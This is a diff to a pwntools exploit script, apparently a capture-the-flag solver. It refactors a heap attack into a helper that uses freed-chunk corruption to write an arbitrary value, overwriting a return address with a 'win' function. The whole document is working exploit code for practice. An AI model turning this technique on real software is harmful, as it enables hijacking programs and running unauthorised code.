@@ -49,16 +49,19 @@ def one_round(io: pwn.process):
 
     win_addr = elf.symbols["win"]
 
-    io.sendline(b"malloc 0 16")
-    io.sendline(b"malloc 1 16")
-    io.sendline(b"free 0")
-    io.sendline(b"free 1")
-    io.sendline(b"scanf 1")
-    io.sendline(return_addr.to_bytes(8, "little"))
-    io.sendline(b"malloc 0 16")
-    io.sendline(b"malloc 0 16")
-    io.sendline(b"scanf 0")
-    io.sendline(win_addr.to_bytes(8, "little"))
+    def write_qword(addr, value):
+        io.sendline(b"malloc 0 16")
+        io.sendline(b"malloc 1 16")
+        io.sendline(b"free 0")
+        io.sendline(b"free 1")
+        io.sendline(b"scanf 1")
+        io.sendline(addr.to_bytes(8, "little"))
+        io.sendline(b"malloc 0 16")
+        io.sendline(b"malloc 1 16")
+        io.sendline(b"scanf 1")
+        io.sendline(value.to_bytes(8, "little"))
+
+    write_qword(return_addr, win_addr)
 
     io.sendline(b"quit")
     io.recvrepeat()
